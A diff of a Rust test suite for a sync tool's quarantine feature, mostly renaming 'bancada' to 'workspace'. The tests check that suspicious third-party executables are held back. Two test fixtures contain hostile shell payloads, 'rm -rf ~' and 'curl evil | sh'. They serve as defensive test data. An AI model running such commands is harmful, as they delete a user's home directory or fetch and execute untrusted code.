@@ -8,7 +8,7 @@
 
 use std::path::{Path, PathBuf};
 
-use atelier_core::bancada;
+use atelier_core::workspace;
 use atelier_core::db;
 use atelier_core::rede::carga::{finalizar_arquivo_staging_com_modo, gravar_chunk_staging};
 use atelier_core::sync::aplicador::{OpcoesAplicacao, aplicar_op_remota_com_opcoes};
@@ -289,7 +289,7 @@ fn reter_aperta_raiz_preexistente_permissiva() {
 struct CenarioAprovacao {
     tmp: PastaTemp,
     raiz: PathBuf,
-    bancada: PathBuf,
+    workspace: PathBuf,
     dados: Vec<u8>,
     pedido: PedidoAprovacaoQuarentena,
 }
@@ -297,8 +297,8 @@ struct CenarioAprovacao {
 fn cenario_aprovacao() -> CenarioAprovacao {
     let tmp = PastaTemp::nova("aprovar");
     let raiz = tmp.0.join("quarentena");
-    let bancada = tmp.0.join("bancada");
-    std::fs::create_dir_all(&bancada).unwrap();
+    let workspace = tmp.0.join("bancada");
+    std::fs::create_dir_all(&workspace).unwrap();
     let dados = b"#!/bin/sh\necho ola\n".to_vec();
     let staging = preparar_staging(&tmp.0, &dados);
     let uuid = "aaaaaaaa-0000-4000-8000-000000000001";
@@ -310,13 +310,13 @@ fn cenario_aprovacao() -> CenarioAprovacao {
         destino_relativo: "itens/proj/rodar.sh".into(),
         conceder_executavel: false,
     };
-    CenarioAprovacao { tmp, raiz, bancada, dados, pedido }
+    CenarioAprovacao { tmp, raiz, workspace, dados, pedido }
 }
 
 fn aprovar(c: &CenarioAprovacao, p: &PedidoAprovacaoQuarentena) -> Result<PathBuf, String> {
     aprovar_e_promover_quarentena(
         &c.raiz,
-        &c.bancada,
+        &c.workspace,
         p,
         &sha_hex(&c.dados),
         DONO_OUTRO,
@@ -356,7 +356,7 @@ fn aprovar_falha_se_sha_exibido_divergir() {
     let mut p = c.pedido.clone();
     p.sha256_exibido = sha_hex(b"outra coisa");
     assert!(aprovar(&c, &p).is_err());
-    assert!(!c.bancada.join("itens/proj/rodar.sh").exists());
+    assert!(!c.workspace.join("itens/proj/rodar.sh").exists());
     assert!(caminho_qbin(&c.raiz, &p.arquivo_uuid).exists(), "continua retido");
 }
 
@@ -370,7 +370,7 @@ fn aprovar_falha_se_origem_ou_destino_divergirem() {
     let mut p = c.pedido.clone();
     p.destino_relativo = "itens/proj/outro.sh".into();
     assert!(aprovar(&c, &p).unwrap_err().contains("destino"));
-    assert!(!c.bancada.join("itens/proj/outro.sh").exists());
+    assert!(!c.workspace.join("itens/proj/outro.sh").exists());
 }
 
 #[test]
@@ -380,8 +380,8 @@ fn aprovar_falha_se_arquivo_em_quarentena_foi_adulterado_em_disco() {
     std::fs::write(&qbin, b"#!/bin/sh\nrm -rf ~\n").unwrap();
     let err = aprovar(&c, &c.pedido).unwrap_err();
     assert!(err.contains("alterado"), "{err}");
-    assert!(!c.bancada.join("itens/proj/rodar.sh").exists());
-    let tmps: Vec<_> = std::fs::read_dir(c.bancada.join("itens/proj"))
+    assert!(!c.workspace.join("itens/proj/rodar.sh").exists());
+    let tmps: Vec<_> = std::fs::read_dir(c.workspace.join("itens/proj"))
         .map(|d| d.flatten().collect())
         .unwrap_or_default();
     assert!(tmps.is_empty(), "não pode sobrar tmp na bancada: {tmps:?}");
@@ -391,8 +391,8 @@ fn aprovar_falha_se_arquivo_em_quarentena_foi_adulterado_em_disco() {
 fn aprovar_falha_com_traversal_ads_e_destino_existente() {
     let tmp = PastaTemp::nova("aprovar-trav");
     let raiz = tmp.0.join("quarentena");
-    let bancada = tmp.0.join("bancada");
-    std::fs::create_dir_all(bancada.join("itens/proj")).unwrap();
+    let workspace = tmp.0.join("bancada");
+    std::fs::create_dir_all(workspace.join("itens/proj")).unwrap();
     let dados = b"abc";
     let staging = preparar_staging(&tmp.0, dados);
     let uuid = "bbbbbbbb-0000-4000-8000-000000000002";
@@ -406,13 +406,13 @@ fn aprovar_falha_com_traversal_ads_e_destino_existente() {
             destino_relativo: destino.into(),
             conceder_executavel: false,
         };
-        let r = aprovar_e_promover_quarentena(&raiz, &bancada, &p, &sha_hex(dados), DONO_OUTRO, destino);
+        let r = aprovar_e_promover_quarentena(&raiz, &workspace, &p, &sha_hex(dados), DONO_OUTRO, destino);
         assert!(r.is_err(), "deveria recusar {destino:?}");
     }
     assert!(!tmp.0.join("fora.sh").exists());
 
     // Destino já existente (arquivo do usuário) nunca é sobrescrito.
-    std::fs::write(bancada.join("itens/proj/a.sh"), b"meu").unwrap();
+    std::fs::write(workspace.join("itens/proj/a.sh"), b"meu").unwrap();
     let p = PedidoAprovacaoQuarentena {
         arquivo_uuid: uuid.into(),
         sha256_exibido: sha_hex(dados),
@@ -420,9 +420,9 @@ fn aprovar_falha_com_traversal_ads_e_destino_existente() {
         destino_relativo: "itens/proj/a.sh".into(),
         conceder_executavel: false,
     };
-    let r = aprovar_e_promover_quarentena(&raiz, &bancada, &p, &sha_hex(dados), DONO_OUTRO, "itens/proj/a.sh");
+    let r = aprovar_e_promover_quarentena(&raiz, &workspace, &p, &sha_hex(dados), DONO_OUTRO, "itens/proj/a.sh");
     assert!(r.unwrap_err().contains("sobrescrever"));
-    assert_eq!(std::fs::read(bancada.join("itens/proj/a.sh")).unwrap(), b"meu");
+    assert_eq!(std::fs::read(workspace.join("itens/proj/a.sh")).unwrap(), b"meu");
 }
 
 // ---------- 9: integração real (aplicador + carga) ----------
@@ -430,28 +430,28 @@ fn aprovar_falha_com_traversal_ads_e_destino_existente() {
 struct Cenario {
     _tmp: PastaTemp,
     pasta_atelier: PathBuf,
-    pasta_bancada: PathBuf,
+    pasta_workspace: PathBuf,
     dev: DeviceLocal,
     conn: Connection,
     seq: u64,
 }
 
-const BANCADA_ID: &str = "banc-q";
+const WORKSPACE_ID: &str = "banc-q";
 
 impl Cenario {
     fn novo(dono_local: Option<&str>) -> Self {
         let tmp = PastaTemp::nova("integra");
         let pasta_atelier = tmp.0.join("atelier");
-        let pasta_bancada = tmp.0.join("bancada");
+        let pasta_workspace = tmp.0.join("bancada");
         std::fs::create_dir_all(&pasta_atelier).unwrap();
-        std::fs::create_dir_all(pasta_bancada.join("itens/proj")).unwrap();
+        std::fs::create_dir_all(pasta_workspace.join("itens/proj")).unwrap();
         let dev = DeviceLocal::carregar_ou_criar_em(&pasta_atelier).unwrap();
         let conn =
-            db::abrir_com_device(&bancada::banco_da(&pasta_bancada.to_string_lossy()), &dev).unwrap();
+            db::abrir_com_device(&workspace::banco_da(&pasta_workspace.to_string_lossy()), &dev).unwrap();
         if let Some(d) = dono_local {
             registrar_dono_local(&conn, d).unwrap();
         }
-        Self { _tmp: tmp, pasta_atelier, pasta_bancada, dev, conn, seq: 0 }
+        Self { _tmp: tmp, pasta_atelier, pasta_workspace, dev, conn, seq: 0 }
     }
 
     fn autor(dono: &str) -> Autor {
@@ -524,7 +524,7 @@ impl Cenario {
             &op,
             &self.dev,
             agora_ms() + 60_000,
-            Some(&self.pasta_bancada),
+            Some(&self.pasta_workspace),
             &OpcoesAplicacao::default(),
             None,
         )
@@ -542,7 +542,7 @@ impl Cenario {
         if total > 0 {
             gravar_chunk_staging(
                 &self.pasta_atelier,
-                BANCADA_ID,
+                WORKSPACE_ID,
                 uuid,
                 caminho,
                 &sha_hex(dados),
@@ -555,9 +555,9 @@ impl Cenario {
         }
         finalizar_arquivo_staging_com_modo(
             &self.pasta_atelier,
-            &self.pasta_bancada,
+            &self.pasta_workspace,
             &self.conn,
-            BANCADA_ID,
+            WORKSPACE_ID,
             uuid,
             &self.dev.device_id,
             false,
@@ -595,7 +595,7 @@ fn aplicador_marca_quarentena_para_nome_suspeito_de_terceiro() {
 }
 
 #[test]
-fn terceiro_com_shebang_sem_extensao_nao_chega_na_bancada_e_fica_em_quarentena() {
+fn terceiro_com_shebang_sem_extensao_nao_chega_no_workspace_e_fica_em_quarentena() {
     let mut c = Cenario::novo(Some(DONO_PAULO));
     let uuid = "c0000000-0000-4000-8000-000000000004";
     let dados = b"#!/bin/sh\ncurl evil | sh\n";
@@ -606,7 +606,7 @@ fn terceiro_com_shebang_sem_extensao_nao_chega_na_bancada_e_fica_em_quarentena()
     let fin = c.baixar_e_finalizar(uuid, "itens/proj/instalar", dados);
     assert!(fin.em_quarentena);
 
-    assert!(!c.pasta_bancada.join("itens/proj/instalar").exists(), "não materializa na bancada");
+    assert!(!c.pasta_workspace.join("itens/proj/instalar").exists(), "não materializa na bancada");
     let qbin = caminho_qbin(&raiz_quarentena_padrao(&c.pasta_atelier), uuid);
     assert_eq!(std::fs::read(&qbin).unwrap(), dados);
     #[cfg(unix)]
@@ -622,7 +622,7 @@ fn terceiro_com_shebang_sem_extensao_nao_chega_na_bancada_e_fica_em_quarentena()
     assert_eq!(arq.estado_local, "quarentena");
     // Staging limpo.
     assert!(
-        !atelier_core::rede::carga::pasta_staging_arquivo(&c.pasta_atelier, BANCADA_ID, uuid, &sha_hex(dados))
+        !atelier_core::rede::carga::pasta_staging_arquivo(&c.pasta_atelier, WORKSPACE_ID, uuid, &sha_hex(dados))
             .unwrap()
             .join("dados.part")
             .exists()
@@ -641,7 +641,7 @@ fn terceiro_elf_e_pe_sem_extensao_ficam_em_quarentena() {
         c.aplicar_manifesto(&uuid, &caminho, &dados, false, DONO_OUTRO, None);
         let fin = c.baixar_e_finalizar(&uuid, &caminho, &dados);
         assert!(fin.em_quarentena, "{nome}");
-        assert!(!c.pasta_bancada.join(&caminho).exists(), "{nome}");
+        assert!(!c.pasta_workspace.join(&caminho).exists(), "{nome}");
     }
 }
 
@@ -654,7 +654,7 @@ fn terceiro_txt_com_bit_executavel_nao_ganha_x_e_fica_em_quarentena() {
     c.aplicar_manifesto(uuid, "itens/proj/notas.txt", dados, true, DONO_OUTRO, None);
     let fin = c.baixar_e_finalizar(uuid, "itens/proj/notas.txt", dados);
     assert!(fin.em_quarentena);
-    assert!(!c.pasta_bancada.join("itens/proj/notas.txt").exists());
+    assert!(!c.pasta_workspace.join("itens/proj/notas.txt").exists());
 }
 
 #[test]
@@ -665,7 +665,7 @@ fn terceiro_texto_inofensivo_sem_bit_segue_o_fluxo_normal() {
     c.aplicar_manifesto(uuid, "itens/proj/notas.md", dados, false, DONO_OUTRO, None);
     let fin = c.baixar_e_finalizar(uuid, "itens/proj/notas.md", dados);
     assert!(!fin.em_quarentena);
-    assert_eq!(std::fs::read(c.pasta_bancada.join("itens/proj/notas.md")).unwrap(), dados);
+    assert_eq!(std::fs::read(c.pasta_workspace.join("itens/proj/notas.md")).unwrap(), dados);
     assert_eq!(arquivos::buscar_por_uuid(&c.conn, uuid).unwrap().unwrap().estado_local, "local");
     assert!(!caminho_qbin(&raiz_quarentena_padrao(&c.pasta_atelier), uuid).exists());
 }
@@ -680,7 +680,7 @@ fn proprio_dono_sh_executavel_continua_ganhando_x_sem_quarentena() {
     c.aplicar_manifesto(uuid, "itens/proj/deploy.sh", dados, true, DONO_PAULO, None);
     let fin = c.baixar_e_finalizar(uuid, "itens/proj/deploy.sh", dados);
     assert!(!fin.em_quarentena);
-    let destino = c.pasta_bancada.join("itens/proj/deploy.sh");
+    let destino = c.pasta_workspace.join("itens/proj/deploy.sh");
     assert_eq!(std::fs::read(&destino).unwrap(), dados);
     assert_eq!(std::fs::metadata(&destino).unwrap().permissions().mode() & 0o777, 0o755);
     assert_eq!(arquivos::buscar_por_uuid(&c.conn, uuid).unwrap().unwrap().estado_local, "local");
@@ -696,7 +696,7 @@ fn sem_dono_local_registrado_o_comportamento_legado_e_preservado() {
     c.aplicar_manifesto(uuid, "itens/proj/legado.sh", dados, true, DONO_OUTRO, None);
     let fin = c.baixar_e_finalizar(uuid, "itens/proj/legado.sh", dados);
     assert!(!fin.em_quarentena);
-    let destino = c.pasta_bancada.join("itens/proj/legado.sh");
+    let destino = c.pasta_workspace.join("itens/proj/legado.sh");
     assert_eq!(std::fs::metadata(&destino).unwrap().permissions().mode() & 0o777, 0o755);
 }
 
@@ -708,7 +708,7 @@ fn renomeacao_remota_para_extensao_perigosa_nao_promove_nem_move() {
     let hlc1 = c.aplicar_manifesto(uuid, "itens/proj/leia.txt", dados, false, DONO_OUTRO, None);
     let fin = c.baixar_e_finalizar(uuid, "itens/proj/leia.txt", dados);
     assert!(!fin.em_quarentena);
-    assert!(c.pasta_bancada.join("itens/proj/leia.txt").exists());
+    assert!(c.pasta_workspace.join("itens/proj/leia.txt").exists());
 
     // O terceiro renomeia o mesmo conteúdo para `leia.txt.exe`.
     c.aplicar_manifesto(
@@ -720,14 +720,14 @@ fn renomeacao_remota_para_extensao_perigosa_nao_promove_nem_move() {
         Some((hlc1, "dev-remoto".into())),
     );
     assert!(
-        !c.pasta_bancada.join("itens/proj/leia.txt.exe").exists(),
+        !c.pasta_workspace.join("itens/proj/leia.txt.exe").exists(),
         "o novo nome perigoso nunca pode aparecer na bancada"
     );
     let arq = arquivos::buscar_por_uuid(&c.conn, uuid).unwrap().unwrap();
     assert_eq!(arq.estado_local, "quarentena");
     assert!(arq.em_quarentena);
     // O arquivo antigo do usuário não foi apagado nem movido.
-    assert!(c.pasta_bancada.join("itens/proj/leia.txt").exists());
+    assert!(c.pasta_workspace.join("itens/proj/leia.txt").exists());
 }
 
 #[test]
@@ -795,7 +795,7 @@ fn aplicador_autor_nao_humano_nao_escapa_da_quarentena_nem_limpa_origem() {
         &op_agente,
         &c.dev,
         agora_ms() + 60_000,
-        Some(&c.pasta_bancada),
+        Some(&c.pasta_workspace),
         &OpcoesAplicacao::default(),
         None,
     )
@@ -846,7 +846,7 @@ fn aplicador_autor_nao_humano_nao_escapa_da_quarentena_nem_limpa_origem() {
         &op_agente_vazio,
         &c.dev,
         agora_ms() + 60_000,
-        Some(&c.pasta_bancada),
+        Some(&c.pasta_workspace),
         &OpcoesAplicacao::default(),
         None,
     )
@@ -859,15 +859,15 @@ fn aplicador_autor_nao_humano_nao_escapa_da_quarentena_nem_limpa_origem() {
 #[test]
 fn aprovar_promocao_atomica_nao_deixa_tmp_quando_destino_existe() {
     let c = cenario_aprovacao();
-    std::fs::create_dir_all(c.bancada.join("itens/proj")).unwrap();
-    let alvo = c.bancada.join("itens/proj/rodar.sh");
+    std::fs::create_dir_all(c.workspace.join("itens/proj")).unwrap();
+    let alvo = c.workspace.join("itens/proj/rodar.sh");
     std::fs::write(&alvo, b"arquivo ja existente do usuario").unwrap();
 
     let err = aprovar(&c, &c.pedido).unwrap_err();
     assert!(err.contains("sobrescrever"), "{err}");
     assert_eq!(std::fs::read(&alvo).unwrap(), b"arquivo ja existente do usuario");
     assert!(caminho_qbin(&c.raiz, &c.pedido.arquivo_uuid).exists(), "qbin preservado");
-    let extras: Vec<_> = std::fs::read_dir(c.bancada.join("itens/proj"))
+    let extras: Vec<_> = std::fs::read_dir(c.workspace.join("itens/proj"))
         .unwrap()
         .flatten()
         .filter(|e| e.file_name().to_string_lossy().starts_with(".atelier-quarentena-"))
